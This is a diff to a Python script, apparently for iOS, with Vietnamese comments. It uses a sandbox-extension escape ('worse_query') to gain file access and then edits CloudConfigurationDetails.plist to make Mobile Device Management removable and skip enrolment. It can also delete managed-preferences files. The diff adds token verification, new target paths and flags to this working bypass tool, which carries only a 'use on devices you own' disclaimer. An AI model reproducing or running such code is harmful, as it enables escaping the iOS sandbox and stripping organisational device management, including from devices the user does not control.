@@ -1,19 +1,16 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-mdm_fix.py — nghiên cứu MDM trên thiết bị của bạn.
+mdm_fix.py v2 — nghiên cứu MDM trên thiết bị của bạn.
 
-Thứ tự:
-  PHASE 1: IsMDMUnremovable = False -> LƯU NGAY -> verify
-  PHASE 2: WHITELIST STRICT CloudConfigurationDetails.plist
-           chỉ giữ 11 key + giá trị cố định, xoá hết còn lại
-           -> LƯU LẦN 2 -> verify
-  PHASE 3: file bên ngoài (stub, managed prefs, db)
-           mặc định chỉ LIỆT KÊ; --clean-external mới xoá
-
-Tự dò AppGroup path theo GROUP_ID (không hardcode UUID).
-ACTION: luôn in các thay đổi thực tế.
-TRACE:  --trace in chi tiết grant/read/write/list.
+Sửa v2 so với v1:
+  1. DEFAULT_PLIST → SystemGroup (worse_query mở được)
+     Target mobile/Library là đất hotd0g — KHÔNG mở được từ a-Shell
+  2. grant() verify token (_grant_opens) sau consume
+     → không còn báo "grant OK" sai khi token không cover được path
+  3. path_exists() phân biệt ENOENT vs EPERM
+  4. --try-mobile-library flag để test path mobile/Library (dự kiến FAIL)
+  5. Cảnh báo rõ: EXTERNAL_DIRS đều ngoài worse_query
 
 Không backup. Chỉ dùng trên thiết bị bạn sở hữu hợp pháp.
 """
@@ -21,12 +18,24 @@ Không backup. Chỉ dùng trên thiết bị bạn sở hữu hợp pháp.
 import os, sys, ctypes, shutil, plistlib, argparse
 
 GROUP_ID = "group.AsheKube.a-Shell"
-APPNAME_FALLBACK = "/private/var/mobile/Containers/Shared/AppGroup/92AF9389-16DE-4834-9D32-9B32AB0F8639"
+APPNAME_FALLBACK = None       # resolve_appname tự dò UUID
 _APPNAME = None
 CACHES = None
 FLAGS = [("std", 0x0000008000000000), ("legacy", 0x0000008100000000)]
 
-DEFAULT_PLIST = "/private/var/mobile/Library/ConfigurationProfiles/CloudConfigurationDetails.plist"
+# Target ĐÚNG — SystemGroup (worse_query mở được)
+DEFAULT_PLIST = (
+    "/private/var/containers/Shared/SystemGroup/"
+    "systemgroup.com.apple.configurationprofiles/Library/ConfigurationProfiles/"
+    "CloudConfigurationDetails.plist"
+)
+
+# Target SAI — mobile/Library (đất hotd0g, không port được từ a-Shell)
+# Dùng --try-mobile-library để thử, sẽ fail ở grant verify
+MOBILE_LIBRARY_PATH = (
+    "/private/var/mobile/Library/ConfigurationProfiles/"
+    "CloudConfigurationDetails.plist"
+)
 
 KEEP_CC = {
     "AutoAdvanceSetup": True,
@@ -44,6 +53,10 @@ KEEP_CC = {
 UNREMOVABLE_KEY = "IsMDMUnremovable"
 CLOUD_KEY = "CloudConfiguration"
 
+# Các thư mục ngoài worse_query — sẽ fail tất cả
+# - /private/var/mobile/Library/* — đất hotd0g
+# - /private/var/db/* — root-owned
+# - /private/var/root/* — root-owned
 EXTERNAL_DIRS = [
     "/private/var/mobile/Library/ConfigurationProfiles",
     "/private/var/mobile/Library/Managed Preferences",
@@ -131,7 +144,7 @@ def resolve_appname():
                     return _APPNAME
         finally:
             _cm.container_query_free(q)
-    if os.path.isdir(APPNAME_FALLBACK):
+    if APPNAME_FALLBACK and os.path.isdir(APPNAME_FALLBACK):
         _APPNAME = APPNAME_FALLBACK
         CACHES = f"{_APPNAME}/Library/Caches"
         trace(f"fallback AppGroup path: {_APPNAME}")
@@ -149,10 +162,35 @@ def _cleanup():
             shutil.rmtree(CACHES)
         elif os.path.exists(CACHES):
             os.unlink(CACHES)
-        # Tạo parent 'Library' để symlink 'Caches' có chỗ đặt; KHÔNG tạo Caches thành dir.
         os.makedirs(os.path.dirname(CACHES), exist_ok=True)
     except OSError:
         pass
+
+def _grant_opens(path):
+    """
+    VERIFY token thật sự mở path — giống WQAccess.m wq_grant_opens.
+    Trả về:
+      True  = path mở được (hoặc path không tồn tại nhưng token OK)
+      False = sandbox EPERM — token không cover path
+    """
+    try:
+        fd = os.open(path, os.O_RDONLY | os.O_NOFOLLOW | os.O_NONBLOCK)
+        os.close(fd)
+        return True
+    except PermissionError as e:
+        if e.errno == 1:  # EPERM = sandbox deny
+            trace(f"_grant_opens: EPERM (sandbox) {path}")
+            return False
+        # EACCES = unix perm, không phải sandbox → token OK
+        trace(f"_grant_opens: EACCES (unix perm — token OK) {path}")
+        return True
+    except FileNotFoundError:
+        # ENOENT — path không tồn tại. Token có thể OK, để op sau báo lỗi
+        trace(f"_grant_opens: ENOENT {path}")
+        return True
+    except OSError as e:
+        trace(f"_grant_opens: OSError {e}")
+        return False
 
 def grant(path):
     trace(f"grant start: {path}")
@@ -187,10 +225,16 @@ def grant(path):
                 h = _sb.sandbox_extension_consume(tok)
                 _cleanup()
                 if h >= 0:
-                    trace(f"grant OK: {path} h={h}")
-                    return h
+                    # VERIFY: token phải thực sự mở được path
+                    if _grant_opens(path):
+                        trace(f"grant OK + verified: {path} h={h} (fl=0x{fl:x})")
+                        return h
+                    else:
+                        trace(f"grant: token (fl=0x{fl:x}) KHÔNG mở được {path}, thử flag khác")
+                        _sb.sandbox_extension_release(h)
+                        continue
         _cleanup()
-    trace(f"grant FAIL: {path}")
+    trace(f"grant FAIL: {path} (thử hết {len(FLAGS)} flags)")
     return None
 
 def release(h):
@@ -242,15 +286,30 @@ def write_bytes(path, data):
     return atomic_write_bytes(path, data)
 
 def path_exists(path):
+    """Trả về True/False, trace rõ ENOENT vs EPERM"""
     trace(f"path_exists: {path}")
     parent = os.path.dirname(os.path.abspath(path))
     h = grant(parent)
     if h is None:
+        trace(f"path_exists: cannot grant {parent}")
         return False
     try:
-        ok = os.path.exists(path)
-        trace(f"path_exists {path} -> {ok}")
-        return ok
+        try:
+            os.stat(path)
+            trace(f"path_exists {path} -> True")
+            return True
+        except FileNotFoundError:
+            trace(f"path_exists {path} -> False (ENOENT — không tồn tại)")
+            return False
+        except PermissionError as e:
+            if e.errno == 1:
+                trace(f"path_exists {path} -> False (EPERM — sandbox vẫn chặn)")
+            else:
+                trace(f"path_exists {path} -> False (EACCES — unix perm)")
+            return False
+        except OSError as e:
+            trace(f"path_exists {path} -> False (OSError {e})")
+            return False
     finally:
         release(h)
 
@@ -536,6 +595,12 @@ def phase3_external(dry_run=False, clean=False):
     print("\n" + "=" * 60)
     print("[PHASE 3] FILE BÊN NGOÀI")
     print("=" * 60)
+    print("[!] LƯU Ý: tất cả đường dẫn dưới đây NGOÀI worse_query:")
+    print("    - /private/var/mobile/Library/* — đất hotd0g (không port được từ a-Shell)")
+    print("    - /private/var/db/* — root-owned")
+    print("    - /private/var/root/* — root-owned")
+    print("    → tất cả sẽ fail 'không tồn tại/không grant được'")
+    print("[*] Đây là thông tin tham khảo, không mong đợi tìm thấy gì.\n")
     action(f"PHASE 3 bắt đầu: clean={clean} dry_run={dry_run}")
     if not clean:
         print("[*] Chế độ LIỆT KÊ (chưa xoá gì). Thêm --clean-external để xoá.")
@@ -552,7 +617,7 @@ def phase3_external(dry_run=False, clean=False):
         print(f"\n=== {base} ===")
         trace(f"check external dir: {base}")
         if not path_exists(base):
-            print("  [!] không tồn tại hoặc không grant được")
+            print("  [!] không tồn tại/không grant được (ngoài worse_query — bình thường)")
             summary["listed"][base] = None
             continue
         try:
@@ -686,24 +751,28 @@ def process(path, dry_run=False, verify_only=False,
 def main():
     ap = argparse.ArgumentParser(prog="mdm_fix.py")
     ap.add_argument("--path", action="append", default=[],
-                    help=f"đường dẫn plist (mặc định {DEFAULT_PLIST})")
+                    help=f"đường dẫn plist (mặc định SystemGroup: {DEFAULT_PLIST})")
     ap.add_argument("--dry-run", action="store_true", help="không ghi/xoá gì")
     ap.add_argument("--verify-only", action="store_true", help="chỉ đọc + verify")
     ap.add_argument("--plan-only", action="store_true", help="chỉ in kế hoạch")
     ap.add_argument("--phase1-only", action="store_true", help="chỉ Phase 1")
-    ap.add_argument("--phase2-only", action="store_true", help="chỉ Phase 2 (bỏ Phase 1)")
-    ap.add_argument("--skip-external", action="store_true",
-                    help="bỏ qua Phase 3 (file bên ngoài)")
-    ap.add_argument("--clean-external", action="store_true",
-                    help="Phase 3: thực sự xoá .stub + file Store/")
-    ap.add_argument("--trace", action="store_true",
-                    help="in chi tiết grant/read/write/list")
+    ap.add_argument("--phase2-only", action="store_true", help="chỉ Phase 2")
+    ap.add_argument("--skip-external", action="store_true", help="bỏ qua Phase 3")
+    ap.add_argument("--clean-external", action="store_true", help="Phase 3 xoá")
+    ap.add_argument("--try-mobile-library", action="store_true",
+                    help="thử target mobile/Library (dự kiến FAIL — ngoài worse_query)")
+    ap.add_argument("--trace", action="store_true", help="in chi tiết")
     args = ap.parse_args()
 
     global TRACE
     TRACE = args.trace
 
-    paths = args.path or [DEFAULT_PLIST]
+    if args.try_mobile_library:
+        paths = [MOBILE_LIBRARY_PATH]
+        print("[*] --try-mobile-library: dùng target mobile/Library (dự kiến FAIL)")
+    else:
+        paths = args.path or [DEFAULT_PLIST]
+
     if args.dry_run:
         print("[*] DRY-RUN toàn bộ.")
     if TRACE:
